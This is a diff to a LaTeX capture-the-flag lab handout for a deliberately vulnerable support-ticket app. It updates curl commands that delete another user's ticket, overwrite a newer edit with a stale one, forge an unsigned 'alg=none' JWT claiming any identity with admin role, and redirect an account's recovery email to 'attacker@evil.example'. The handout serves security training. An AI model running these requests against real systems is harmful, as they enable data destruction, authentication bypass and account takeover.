@@ -82,16 +82,23 @@ show the signature is never checked at all, and hijack an account's recovery con
 
 \begin{enumerate}[leftmargin=1.6em,itemsep=1pt,topsep=2pt]
   \item permanently delete a record you do not own (\textbf{flag});
-  \item overwrite a newer edit with a stale one (no concurrency control);
+  \item overwrite a newer edit with a stale one --- no concurrency control (\textbf{flag, shared});
   \item forge an ``alg=none'' token and reach the admin console (\textbf{flag});
-  \item show the forgery accepts any identity and role (full auth bypass);
+  \item show the forgery accepts any identity and role --- full auth bypass (\textbf{flag, shared});
   \item change an account's recovery contact with no verification (\textbf{flag}).
 \end{enumerate}
 
-Every task is from \textbf{Kali} (\cmd{curl}). Sign in as \cmd{alice}; keep one cookie
-jar \cmd{jar}; the write endpoints need your CSRF token. Replace \cmd{<ip>:<port>} and
-\cmd{<token>}. Note the API prefix: ticket actions live under
-\cmd{/support/api/tickets/<id>/...}.
+Every task is from \textbf{Kali} (\cmd{curl}). Sign in as \cmd{alice} and keep one
+cookie jar \cmd{jar}. The write endpoints (delete, edit, recovery) need your CSRF
+token --- read it once into \cmd{\$tok} (used in the write commands below):
+
+\begin{shbox}
+tok=$(curl -s -b jar http://<ip>:<port>/support/dashboard \
+      | grep -oP '(?<=name="csrf" content=")[^"]+')
+\end{shbox}
+
+Replace \cmd{<ip>:<port>} with your target. Note the API prefix: ticket actions live
+under \cmd{/support/api/tickets/<id>/...}.
 
 % ---------------- Q44 ----------------
 \section{Destroy a record (flag)}
@@ -102,8 +109,8 @@ jar \cmd{jar}; the write endpoints need your CSRF token. Replace \cmd{<ip>:<port
 \begin{shbox}
 curl -s -b jar -X POST \
   http://<ip>:<port>/support/api/tickets/21/delete \
-  -H "X-CSRF-Token: <token>" | jq
-# confirm it is gone:
+  -H "X-CSRF-Token: $tok" | jq
+# confirm it is gone (404 is not JSON, so a jq parse error here means deleted):
 curl -s -b jar http://<ip>:<port>/support/api/tickets/21 | jq
 \end{shbox}
 
@@ -112,12 +119,17 @@ curl -s -b jar http://<ip>:<port>/support/api/tickets/21 | jq
 
 \expected{The delete succeeds (\cmd{foreign} true, since it is not your ticket) and
 returns a \cmd{G07\{...\}} flag; the follow-up read returns 404 --- the record and its
-comments are gone. That flag is your capture.}
+comments are gone. A 404 is not JSON, so \cmd{jq} prints ``parse error'' on the
+confirm step: that is the expected ``it's gone'' signal, not a failure. That flag is
+your capture.}
+\rednote{\#21 is a disposable fixture (``safe to delete in Exercise~9''). A reset
+---\,\cmd{build-all.sh run}, or restoring the base overlay\,--- re-plants \#20 and
+\#21, so this deletion is fully reversible.}
 \record{\textbf{capture} the \cmd{G07\{...\}} flag; note the record no longer exists
-(integrity and availability loss).}
+(integrity and availability loss). Reset restores \#21.}
 
 % ---------------- Q37 ----------------
-\section{Overwrite a newer change with a stale one}
+\section{Overwrite a newer change with a stale one (flag)}
 
 \taskbox{Kali terminal (\cmd{curl}).}{Show the edit endpoint has no concurrency control:
 a write based on an old copy silently destroys a newer edit, with no conflict signal.}
@@ -131,11 +143,11 @@ curl -s -b jar http://<ip>:<port>/support/api/tickets/20 | jq '.body'
 
 # a newer edit lands (imagine support correcting the record):
 curl -s -b jar -X POST http://<ip>:<port>/support/api/tickets/20/edit \
-  -H "X-CSRF-Token: <token>" --data-urlencode "body=rev2 - corrected by support"
+  -H "X-CSRF-Token: $tok" --data-urlencode "body=rev2 - corrected by support"
 
 # you write back a STALE body - no revision / If-Match is required:
 curl -s -b jar -X POST http://<ip>:<port>/support/api/tickets/20/edit \
-  -H "X-CSRF-Token: <token>" \
+  -H "X-CSRF-Token: $tok" \
   --data-urlencode "body=rev3 - stale overwrite, never saw rev2"
 
 # rev2 is gone:
@@ -144,9 +156,13 @@ curl -s -b jar http://<ip>:<port>/support/api/tickets/20 | jq '.body'
 
 \expected{Every write is accepted unconditionally --- there is no version token, no
 \cmd{If-Match}, no 409/412 conflict --- so your stale rev3 overwrites rev2 and the
-``corrected by support'' change is lost with no warning.}
-\record{the lost update: rev2 vanished although you never saw it. Recorded finding
-(lost-update / missing optimistic concurrency), not a flag.}
+``corrected by support'' change is lost with no warning. Fixture \#20 is owned by the
+internal desk, not you, so each of these edits is a \emph{foreign} write: the edit
+response returns \cmd{foreign: true} and a \cmd{G07\{...\}} \cmd{S06} flag --- the
+same unauthenticated-write flag as Exercise~7. That flag is your capture.}
+\record{\textbf{capture} the \cmd{G07\{...\}} (\cmd{S06}) from the edit response, and
+the lost update: rev2 vanished although you never saw it (missing optimistic
+concurrency). Same \cmd{S06} as Ex7 --- redeem once.}
 
 % ---------------- Q39 ----------------
 \section{Forge a token and become admin (flag)}
@@ -160,7 +176,7 @@ signature is not checked) and whose payload claims \cmd{role=admin}:
 \begin{shbox}
 # 1. real token format:
 curl -s -b jar -X POST http://<ip>:<port>/support/api/token \
-  -H "X-CSRF-Token: <token>" | jq
+  -H "X-CSRF-Token: $tok" | jq
 
 # 2. forge an unsigned admin token (empty signature -> trailing dot):
 H=$(printf '{"alg":"none","typ":"JWT"}'        | basenc --base64url | tr -d '=')
@@ -183,7 +199,7 @@ with nothing. That flag is your capture.}
 signature (\cmd{alg=none}).}
 
 % ---------------- Q40 ----------------
-\section{Be anyone, any role (full auth bypass)}
+\section{Be anyone, any role (flag --- shared)}
 
 \taskbox{Kali terminal (\cmd{curl}).}{Show the signature is never checked, so you can
 assert \emph{any} identity together with the admin role --- not just your own.}
@@ -197,11 +213,13 @@ curl -s http://<ip>:<port>/support/api/admin/flag \
   -H "Authorization: Bearer $H.$P2." | jq
 \end{shbox}
 
-\expected{The console still accepts it: the \cmd{sub} (identity) and \cmd{role} are
-taken entirely from the unsigned token, so you can impersonate any principal at any
-privilege. The signature provides no protection whatsoever.}
-\record{that a token claiming another identity + admin was accepted; recorded finding
-(total authentication bypass / privilege escalation), not a separate flag.}
+\expected{The console still accepts it and returns the \cmd{G07\{...\}} \cmd{S08} flag
+again: the \cmd{sub} (identity) and \cmd{role} are taken entirely from the unsigned
+token, so you can impersonate any principal at any privilege. The signature provides
+no protection whatsoever --- same flag as Task~3, now proven total.}
+\record{\textbf{capture} the \cmd{G07\{...\}} (\cmd{S08}) the console returned for the
+other-identity token; note the bypass is total (identity and role both forged). Same
+\cmd{S08} as Task~3 --- redeem once.}
 
 % ---------------- Q38 ----------------
 \section{Hijack an account's recovery (flag)}
@@ -212,7 +230,7 @@ re-authenticates you --- the first move of an account takeover.}
 
 \begin{shbox}
 curl -s -b jar -X POST http://<ip>:<port>/support/api/account/recovery \
-  -H "X-CSRF-Token: <token>" -H "Content-Type: application/json" \
+  -H "X-CSRF-Token: $tok" -H "Content-Type: application/json" \
   -d '{"recovery_email":"attacker@evil.example"}' | jq
 \end{shbox}
 
@@ -227,14 +245,15 @@ effect unverified.}
 
 \begin{itemize}[leftmargin=1.4em,itemsep=1pt,topsep=2pt]
   \item \textbf{Q44} --- deleted a record you do not own \textbf{(flag)};
-  \item \textbf{Q37} --- overwrote a newer edit with a stale one (data capture);
+  \item \textbf{Q37} --- stale overwrite of fixture \#20, a foreign write returning \cmd{S06} \textbf{(flag, shared)};
   \item \textbf{Q39} --- forged an \cmd{alg=none} token to reach admin \textbf{(flag)};
-  \item \textbf{Q40} --- showed any identity + role is accepted (data capture);
+  \item \textbf{Q40} --- any identity + role accepted, \cmd{S08} again \textbf{(flag, shared)};
   \item \textbf{Q38} --- hijacked an account's recovery contact \textbf{(flag)}.
 \end{itemize}
 
-Three redeemable flags (Q44, Q39, Q38) go on the CTF page under type
-\textbf{SUASploitable}. Q37 and Q40 are recorded findings. \textbf{That completes the
-Werkblick case.}
+Every task maps to a redeemable flag on the CTF page under type
+\textbf{SUASploitable}: \cmd{DESTROY} (Q44), \cmd{S06} (Q37 --- the same write flag as
+Ex7), \cmd{S08} (Q39, and again in Q40) and \cmd{ACCTINT} (Q38). \textbf{That
+completes the Werkblick case.}
 
 \end{document}
